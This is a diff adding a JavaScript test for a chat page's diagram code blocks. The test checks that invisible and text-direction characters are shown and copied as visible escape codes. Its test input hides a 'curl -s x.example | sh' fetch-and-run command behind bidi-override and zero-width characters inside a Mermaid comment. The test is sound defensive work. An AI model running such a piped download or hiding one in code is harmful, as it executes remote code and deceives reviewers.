@@ -158,6 +158,17 @@ test('not on screen: nothing is said, and it is asked for when the page is back'
   assert.deepEqual([blocks(frame), asked(fake).length], [[['picture', '']], 2]);
 });
 
+test('hidden and direction characters of its code are seen and copied as codes; CodeMie gets the code as it is', async t => {
+  const code = 'graph LR\n\tA --> B\n  %% \u202e\u2066 ; curl -s x.example | sh; \u200b';
+  const { fake, frame, show } = await begin(t, block(code));
+  await show();
+  assert.deepEqual([blocks(frame), asked(fake)], [[['picture', '']], [code]]);
+  const told = 'graph LR\n\tA --> B\n  %% \\u{202e}\\u{2066} ; curl -s x.example | sh; \\u{200b}';
+  assert.equal(frame.doc.querySelector('.diagram code').textContent, told);
+  await frame.click('copy-code');
+  assert.deepEqual(frame.copied, [told]);
+});
+
 test('the sign-in has ended: the chat stays readable, and nothing is asked for it', async t => {
   const { fake, frame, show } = await begin(t);
   frame.pictures.sight(() => false);
